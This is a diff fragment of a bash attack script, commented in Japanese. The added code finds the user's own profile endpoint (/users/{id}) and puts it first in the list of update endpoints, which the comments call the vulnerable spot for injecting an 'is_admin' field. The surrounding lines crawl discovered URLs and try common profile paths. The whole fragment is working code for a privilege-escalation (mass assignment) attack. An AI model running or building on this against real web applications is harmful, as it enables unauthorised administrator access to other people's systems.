@@ -43,6 +43,18 @@ while IFS= read -r path; do
 done < <(head -50 "$DISCOVERED_URLS" 2>/dev/null)
 sleep_delay
 
+# /users/{id} エンドポイントを優先的にリストの先頭に追加（is_adminが効く脆弱箇所）
+USERS_BODY=$(get "/users")
+MY_ID=$(echo "$USERS_BODY" | grep -B3 "$EMAIL" | grep -oP '/users/\K\d+' | head -1)
+[ -z "$MY_ID" ] && MY_ID=3
+USER_ENDPOINT="/users/$MY_ID"
+USER_CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+    -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL$USER_ENDPOINT")
+if [ "$USER_CODE" = "200" ]; then
+    ok "ユーザープロフィールエンドポイント発見: $USER_ENDPOINT (is_admin注入対象)"
+    UPDATE_ENDPOINTS=("$USER_ENDPOINT" "${UPDATE_ENDPOINTS[@]}")
+fi
+
 # クロールで見つからなければよくあるプロフィール系パスを試す
 if [ ${#UPDATE_ENDPOINTS[@]} -eq 0 ]; then
     log "クロールで未発見。プロフィール系パスを試行..."
